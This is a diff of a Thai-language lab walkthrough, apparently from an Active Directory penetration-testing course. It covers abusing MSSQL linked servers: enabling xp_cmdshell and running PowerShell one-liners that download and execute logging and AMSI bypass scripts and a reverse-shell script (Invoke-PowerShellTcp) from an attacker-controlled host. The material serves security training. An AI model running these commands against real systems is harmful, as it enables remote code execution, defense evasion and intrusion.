@@ -114,7 +114,7 @@ Get-SQLServerLinkCrawl -Instance dcorp-mssql.dollarcorp.moneycorp.local  -Query 
 **ขั้นที่ 6 — เปิด xp_cmdshell ถ้ายังไม่เปิด**
 
 ```powershell
-EXECUTE('sp_configure ''xp_cmdshell'',1;reconfigure;') AT "eu-sql"
+Get-SQLServerLinkCrawl -Instance dcorp-mssql -Query "EXECUTE('sp_configure ''xp_cmdshell'',1;reconfigure;') AT ""EU-SQL39.EU.EUROCORP.LOCAL""" -QueryTarget eu-sql39
 ```
 
 → xp_cmdshell คือ Feature ที่ให้รัน OS Command จาก SQL ได้ครับ
@@ -127,7 +127,7 @@ EXECUTE('sp_configure ''xp_cmdshell'',1;reconfigure;') AT "eu-sql"
 Get-SQLServerLinkCrawl -Instance dcorp-mssql -Query "exec master..xp_cmdshell 'powershell -c iex (iwr http://172.16.100.X/Invoke-PowerShellTcp.ps1 -UseBasicParsing)'" -QueryTarget eu-sql
 ```
 
-```
+```powershell
  Get-SQLServerLinkCrawl -Instance dcorp-mssql -Query 'exec master..xp_cmdshell ''powershell -c "iex (iwr -UseBasicParsing http://172.16.100.68/sbloggingbypass.txt);iex (iwr -UseBasicParsing http://172.16.100.68/Amsi-Byp.txt);iex (iwr -UseBasicParsing http://172.16.100.68/Invoke-PowerShellTcpEx.ps1)"''' -QueryTarget eu-sqlx 
 ```
 
